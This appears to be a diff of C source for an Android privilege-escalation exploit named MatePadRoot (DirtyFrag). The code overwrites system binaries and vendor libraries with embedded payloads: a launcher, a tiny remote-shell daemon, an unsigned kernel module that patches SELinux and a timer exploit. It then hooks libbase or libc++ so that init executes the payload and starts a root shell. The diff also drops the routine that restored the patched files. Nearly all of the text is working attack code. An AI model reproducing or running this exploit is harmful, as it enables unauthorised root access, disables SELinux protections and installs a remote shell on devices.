@@ -19,8 +19,9 @@
 
 #define eos(s) (s + strlen(s))
 
+/* ANG-L21 (API 29): no runtime APEX, binary lives in /system/bin */
 static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
-static char    *libcxx_ko_target;
+static char    g_target_path[64];
 
 static int      g_encap_port;
 static int      g_sender_port;
@@ -33,7 +34,7 @@ struct PatchRestore {
     uint8_t     tramp_orig[16];
     uint64_t    shell_off;
     uint32_t    shell_padded;
-    char        shell_orig[1024];
+    char        shell_orig[2048];
     int         valid;
 };
 
@@ -65,9 +66,9 @@ static int spawn_crash_dump(off_t offset, int write_fd, int target_fd, const cha
     if (pid == 0) {
         if (write_fd != target_fd && dup2(write_fd, target_fd) < 0) _exit(1);
         if (mode)
-            execl(kCrashDump, "crashdump64", offstr, libcxx_ko_target, mode, NULL);
+            execl(kCrashDump, "crashdump64", offstr, g_target_path, mode, NULL);
         else
-            execl(kCrashDump, "crashdump64", offstr, libcxx_ko_target, NULL);
+            execl(kCrashDump, "crashdump64", offstr, g_target_path, NULL);
         _exit(1);
     }
     int st = 0;
@@ -234,33 +235,12 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
     return rc;
 }
 
-/* ---- KO and splicehelper blobs ---- */
+/* ---- embedded payloads ---- */
 
 extern char libcxx_start[];
 extern char libcxx_data[];
 extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
-extern uint32_t libcxx_ko_target_off;
-
-asm(
-    ".section .rodata\n"
-    ".global dfroot_ko_12_5_10_start\n.global dfroot_ko_12_5_10_end\n"
-    "dfroot_ko_12_5_10_start:\n.incbin \"ko/dfroot-android12-5.10.ko\"\ndfroot_ko_12_5_10_end:\n"
-    ".global dfroot_ko_13_5_10_start\n.global dfroot_ko_13_5_10_end\n"
-    "dfroot_ko_13_5_10_start:\n.incbin \"ko/dfroot-android13-5.10.ko\"\ndfroot_ko_13_5_10_end:\n"
-    ".global dfroot_ko_13_5_15_start\n.global dfroot_ko_13_5_15_end\n"
-    "dfroot_ko_13_5_15_start:\n.incbin \"ko/dfroot-android13-5.15.ko\"\ndfroot_ko_13_5_15_end:\n"
-    ".global dfroot_ko_14_5_15_start\n.global dfroot_ko_14_5_15_end\n"
-    "dfroot_ko_14_5_15_start:\n.incbin \"ko/dfroot-android14-5.15.ko\"\ndfroot_ko_14_5_15_end:\n"
-    ".global dfroot_ko_14_6_1_start\n.global dfroot_ko_14_6_1_end\n"
-    "dfroot_ko_14_6_1_start:\n.incbin \"ko/dfroot-android14-6.1.ko\"\ndfroot_ko_14_6_1_end:\n"
-    ".global dfroot_ko_15_6_6_start\n.global dfroot_ko_15_6_6_end\n"
-    "dfroot_ko_15_6_6_start:\n.incbin \"ko/dfroot-android15-6.6.ko\"\ndfroot_ko_15_6_6_end:\n"
-    ".global dfroot_ko_16_6_12_start\n.global dfroot_ko_16_6_12_end\n"
-    "dfroot_ko_16_6_12_start:\n.incbin \"ko/dfroot-android16-6.12.ko\"\ndfroot_ko_16_6_12_end:\n"
-    ".global dfroot_ko_17_6_18_start\n.global dfroot_ko_17_6_18_end\n"
-    "dfroot_ko_17_6_18_start:\n.incbin \"ko/dfroot-android17-6.18.ko\"\ndfroot_ko_17_6_18_end:\n"
-);
 
 asm(
     ".section .rodata\n"
@@ -268,61 +248,42 @@ asm(
     "splice_helper_start:\n.incbin \"splicehelper\"\nsplice_helper_end:\n"
 );
 
-extern char dfroot_ko_12_5_10_start[], dfroot_ko_12_5_10_end[];
-extern char dfroot_ko_13_5_10_start[], dfroot_ko_13_5_10_end[];
-extern char dfroot_ko_13_5_15_start[], dfroot_ko_13_5_15_end[];
-extern char dfroot_ko_14_5_15_start[], dfroot_ko_14_5_15_end[];
-extern char dfroot_ko_14_6_1_start[],  dfroot_ko_14_6_1_end[];
-extern char dfroot_ko_15_6_6_start[],  dfroot_ko_15_6_6_end[];
-extern char dfroot_ko_16_6_12_start[], dfroot_ko_16_6_12_end[];
-extern char dfroot_ko_17_6_18_start[], dfroot_ko_17_6_18_end[];
+asm(
+    ".section .rodata\n"
+    ".global launcher_start\n.global launcher_end\n"
+    "launcher_start:\n.incbin \"launcher\"\nlauncher_end:\n"
+);
+extern char launcher_start[], launcher_end[];
+
+asm(
+    ".section .rodata\n"
+    ".global tiny_rshd_start\n.global tiny_rshd_end\n"
+    "tiny_rshd_start:\n.incbin \"tiny_rshd\"\ntiny_rshd_end:\n"
+);
+extern char tiny_rshd_start[], tiny_rshd_end[];
+
+asm(
+    ".section .rodata\n"
+    ".global matepadroot_ko_start\n.global matepadroot_ko_end\n"
+    "matepadroot_ko_start:\n.incbin \"matepadroot.ko\"\nmatepadroot_ko_end:\n"
+);
+extern char matepadroot_ko_start[], matepadroot_ko_end[];
+
+asm(
+    ".section .rodata\n"
+    ".global timer_dyn_start\n.global timer_dyn_end\n"
+    "timer_dyn_start:\n.incbin \"timer_dyn\"\ntimer_dyn_end:\n"
+);
+extern char timer_dyn_start[], timer_dyn_end[];
+
+asm(
+    ".section .rodata\n"
+    ".global bky_profile_start\n.global bky_profile_end\n"
+    "bky_profile_start:\n.incbin \"bky_profile.bin\"\nbky_profile_end:\n"
+);
+extern char bky_profile_start[], bky_profile_end[];
+
 extern char splice_helper_start[], splice_helper_end[];
-
-struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
-
-static const struct KoImage *select_ko_image(int andr, int major, int minor) {
-    static const struct KoImage imgs[] = {
-        {12, 5, 10, dfroot_ko_12_5_10_start, dfroot_ko_12_5_10_end},
-        {13, 5, 10, dfroot_ko_13_5_10_start, dfroot_ko_13_5_10_end},
-        {13, 5, 15, dfroot_ko_13_5_15_start, dfroot_ko_13_5_15_end},
-        {14, 5, 15, dfroot_ko_14_5_15_start, dfroot_ko_14_5_15_end},
-        {14, 6,  1, dfroot_ko_14_6_1_start,  dfroot_ko_14_6_1_end},
-        {15, 6,  6, dfroot_ko_15_6_6_start,  dfroot_ko_15_6_6_end},
-        {16, 6, 12, dfroot_ko_16_6_12_start, dfroot_ko_16_6_12_end},
-        {17, 6, 18, dfroot_ko_17_6_18_start, dfroot_ko_17_6_18_end},
-    };
-    const struct KoImage *fb = NULL;
-    for (size_t i = 0; i < sizeof(imgs)/sizeof(imgs[0]); i++) {
-        if (imgs[i].kver_major != major || imgs[i].kver_minor != minor) continue;
-        if (imgs[i].android_release == andr) return &imgs[i];
-        if (!fb) fb = &imgs[i];
-    }
-    return fb;
-}
-
-static int read_device_versions(int *andr, int *major, int *minor) {
-    struct utsname u;
-    if (uname(&u) != 0) return -1;
-    if (sscanf(u.release, "%d.%d", major, minor) != 2) return -1;
-    const char *m = strstr(u.release, "android");
-    if (!m) {
-        printf("uname -r is missing Android version, trying getprop\n");
-
-        char vendor_ver[5];
-        char release[15];
-
-        FILE *f = popen("getprop ro.vendor.build.version.release", "r");
-        fgets(vendor_ver, sizeof(vendor_ver), f);
-        pclose(f);
-
-        sprintf(release, "android");
-        sprintf(eos(release), "%s", vendor_ver);
-
-        m = release;
-    }
-    *andr = atoi(m + 7);
-    return (*andr > 0) ? 0 : -1;
-}
 
 /* Pad payload to a multiple of 16 bytes in a heap buffer. Caller must free(). */
 static char *pad16(const char *data, size_t len, size_t *out_len) {
@@ -359,38 +320,6 @@ static int patch_helper(void) {
     return 0;
 }
 
-static int patch_ko(void) {
-    int andr = 0, major = 0, minor = 0;
-    if (read_device_versions(&andr, &major, &minor) != 0) {
-        printf("Can't parse kernel version - Non-GKI device? (unsupported)\n"); return 1;
-    }
-    const struct KoImage *ko = select_ko_image(andr, major, minor);
-    if (!ko) {
-        printf("Unsupported kernel %d.%d android %d\n", major, minor, andr); return 1;
-    }
-    printf("Using KMI: android%d-%d.%d\n",
-             ko->android_release, ko->kver_major, ko->kver_minor);
-
-    size_t len;
-    char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
-    if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
-    printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
-    int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
-    free(buf);
-    if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
-    return ret;
-}
-
-static void cleanup(void) {
-    if (!g_libcxx_r.valid) return;
-    printf("\n=== cleanup ===\n");
-    printf("restoring trampoline in %s\n", g_libcxx_r.lib);
-    patch_file_cbc(g_libcxx_r.lib, (char *)g_libcxx_r.tramp_orig, 16,
-                   (size_t)g_libcxx_r.tramp_aligned, 0);
-    printf("restoring shellcode in %s\n", g_libcxx_r.lib);
-    patch_file_cbc(g_libcxx_r.lib, g_libcxx_r.shell_orig, g_libcxx_r.shell_padded,
-                   (size_t)g_libcxx_r.shell_off, 0);
-}
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint32_t *first_insn,
@@ -469,19 +398,6 @@ static int createOrphanProcess(void) {
     return 0;
 }
 
-static const char *detect_ko_target(void) {
-    static const char *const candidates[] = {
-        "/vendor/lib64/libbinderdebug.so",
-        "/vendor/lib64/libstagefrighthw.so",
-        "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
-    };
-    for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
-        if (access(candidates[i], F_OK) == 0)
-            return candidates[i];
-    }
-    return candidates[0];
-}
-
 static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
     if (strlen(hex) != len * 2) return -1;
     for (size_t i = 0; i < len; i++) {
@@ -525,84 +441,121 @@ static int setup(int argc, char **argv) {
     g_seq         = 1;
     memcpy(g_aes_key, aes_key, 32);
 
-    const char *ko_target = detect_ko_target();
-    libcxx_ko_target = libcxx_data + libcxx_ko_target_off;
-    strncpy(libcxx_ko_target, ko_target, 63);
-    libcxx_ko_target[63] = '\0';
-
-    printf("=== setup ===\n");
-    printf("found ko_target: %s\n", ko_target);
+    printf("=== MatePadRoot (DirtyFrag) setup ===\n");
     printf("encap port: %d\n", encap_port);
     printf("spi: 0x%x\n", spi);
     return 0;
 }
 
+static void set_target(const char *path) {
+    snprintf(g_target_path, sizeof(g_target_path), "%s", path);
+}
+
+static int patch_dumpstate_route(void) {
+    printf("\n=== dumpstate root route ===\n");
+    if (patch_helper() != 0) {
+        printf("dumpstate: patch_helper failed\n");
+        return 3;
+    }
+    size_t plen;
+    char *buf = pad16(launcher_start, (size_t)(launcher_end - launcher_start), &plen);
+    if (!buf) return 3;
+    set_target("/system/bin/dumpstate");
+    printf("dumpstate launcher: patching %zu bytes to /system/bin/dumpstate\n", plen);
+    int ret = patch_file_cbc("/system/bin/dumpstate", buf, plen, 0, 1);
+    free(buf);
+    printf("dumpstate patch rc=%d\n", ret);
+    if (ret) return 4;
+
+    buf = pad16(tiny_rshd_start, (size_t)(tiny_rshd_end - tiny_rshd_start), &plen);
+    if (!buf) return 3;
+    set_target("/system/bin/mini-keyctl");
+    printf("mini-keyctl payload: patching %zu bytes\n", plen);
+    ret = patch_file_cbc("/system/bin/mini-keyctl", buf, plen, 0, 1);
+    free(buf);
+    printf("mini-keyctl patch rc=%d\n", ret);
+    if (ret) return 5;
+    return 0;
+}
+
+static int patch_runtime_payloads(void) {
+    printf("\n=== kernel module / timer payloads ===\n");
+    size_t plen;
+    char *buf;
+
+    /* 1. Unsigned SELinux AVC-patch module -> vendor_file container. */
+    buf = pad16(matepadroot_ko_start, (size_t)(matepadroot_ko_end - matepadroot_ko_start), &plen);
+    if (!buf) return 3;
+    set_target("/vendor/lib64/libstagefrighthw.so");
+    printf("matepadroot.ko: patching %zu bytes to /vendor/lib64/libstagefrighthw.so\n", plen);
+    int ret = patch_file_cbc("/vendor/lib64/libstagefrighthw.so", buf, plen, 0, 1);
+    free(buf);
+    printf("matepadroot.ko patch rc=%d\n", ret);
+    if (ret) return 4;
+
+    /* 2. Dynamic timer exploit -> unused system_file container (NOTICE.txt). */
+    buf = pad16(timer_dyn_start, (size_t)(timer_dyn_end - timer_dyn_start), &plen);
+    if (!buf) return 3;
+    set_target("/system/bin/ld.mc");
+    printf("timer_dyn: patching %zu bytes to /system/bin/ld.mc\n", plen);
+    ret = patch_file_cbc("/system/bin/ld.mc", buf, plen, 0, 0);
+    free(buf);
+    printf("timer_dyn patch rc=%d\n", ret);
+    if (ret) return 5;
+
+    /* 3. Timer profile JSON -> unused system_file container. */
+    buf = pad16(bky_profile_start, (size_t)(bky_profile_end - bky_profile_start), &plen);
+    if (!buf) return 3;
+    set_target("/system/etc/native_packages_z.xml");
+    printf("bky_profile: patching %zu bytes to /system/etc/native_packages_z.xml\n", plen);
+    ret = patch_file_cbc("/system/etc/native_packages_z.xml", buf, plen, 0, 0);
+    free(buf);
+    printf("bky_profile patch rc=%d\n", ret);
+    if (ret) return 6;
+
+    return 0;
+}
+
 static int exploit(void) {
     printf("\n=== exploit (patching files) ===\n");
-
-    int rc = 3;
-    if (patch_helper()) goto done;
-    if (patch_ko()) goto done;
-    int hook_rc = patch_hook("/system/lib64/libc++.so",
-                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
-    /* Target selection returns 1 before writing. libbase's logging destructor
-     * also runs when init reaps an orphan, and may have more executable slack. */
-    if (hook_rc == 1)
-        hook_rc = patch_hook("/system/lib64/libbase.so",
+    if (patch_dumpstate_route() != 0) {
+        printf("ERROR: dumpstate root route patch failed\n");
+        return 3;
+    }
+    if (patch_runtime_payloads() != 0) {
+        printf("ERROR: runtime payload patch failed\n");
+        return 3;
+    }
+    printf("\n=== installing hook ===\n");
+    /* Bridge into init: hook libbase LogMessage destructor; when init reaps
+     * our orphan it logs on its main thread and executes the payload. */
+    int hook_rc = patch_hook("/system/lib64/libbase.so",
                              "_ZN7android4base10LogMessageD1Ev",
                              libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
                              &g_libcxx_r);
-    if (hook_rc) goto done;
-
-    rc = 2;
-    usleep(500000);
-    
-    printf("\n=== init  ===\n");
-    createOrphanProcess();
-
-    static const struct {
-        const char *path;
-        const char *msg;
-        int         rc;
-    } markers[] = {
-        { "/dev/df",    "libc++: loading custom module",                    -1 },
-        { "/dev/dfm0",  "kernel module: launching bootstrap",               -1 },
-        { "/dev/dfm1",  "bootstrap: loading app preferences file",          -1 },
-        { "/dev/dfme0", "bootstrap: ERROR - reading prefs failed",           1 },
-        { "/dev/dfm2",  "bootstrap: cloning zygote env",                    -1 },
-        { "/dev/dfmw0", "bootstrap: WARNING - clone zygote env failed",     -1 },
-        { "/dev/dfm3",  "bootstrap: setting partitions ro",                 -1 },
-        { "/dev/dfmw1", "bootstrap: WARNING - set partitions ro failed",    -1 },
-        { "/dev/dfm4",  "bootstrap: disabling ksu modules",                 -1 },
-        { "/dev/dfme1", "bootstrap: ERROR - disable modules failed",         1 },
-        { "/dev/dfm5",  "bootstrap: starting SU daemon",                    -1 },
-        { "/dev/dfm6",  "ksud start: SUCCESS",                               0 },
-        { "/dev/dfme2", "ksud start: ERROR - ksud nonzero exit",             1 },
-    };
-    int seen[sizeof(markers)/sizeof(markers[0])] = {0};
-
-    for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
-        usleep(10000);
-        for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
-            if (!seen[j] && access(markers[j].path, F_OK) == 0) {
-                seen[j] = 1;
-                printf("%s\n", markers[j].msg);
-                if (markers[j].rc >= 0) { rc = markers[j].rc; goto done; }
-            }
-        }
+    printf("hook(libbase) rc=%d\n", hook_rc);
+    if (hook_rc) {
+        hook_rc = patch_hook("/system/lib64/libc++.so",
+                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                             &g_libcxx_r);
+        printf("hook(libc++) rc=%d\n", hook_rc);
     }
-    printf("timeout: ERROR - check logcat & dmesg\n");
-done:
-    if (rc == 3) printf("patch: ERROR - failed to patch files\n");
-    return rc;
+    if (hook_rc) {
+        printf("patch: ERROR - failed to install hook\n");
+        return 3;
+    }
+
+    printf("\n=== init ===\n");
+    for (int i = 0; i < 12; i++) { createOrphanProcess(); usleep(150000); }
+    sleep(5);
+    printf("done - root shell and automatic SELinux patch starting\n");
+    return 0;
 }
 
 int main(int argc, char **argv) {
     setvbuf(stdout, NULL, _IONBF, 0);
     if (setup(argc, argv) != 0) return 2;
     int rc = exploit();
-    cleanup();
     return rc;
 }
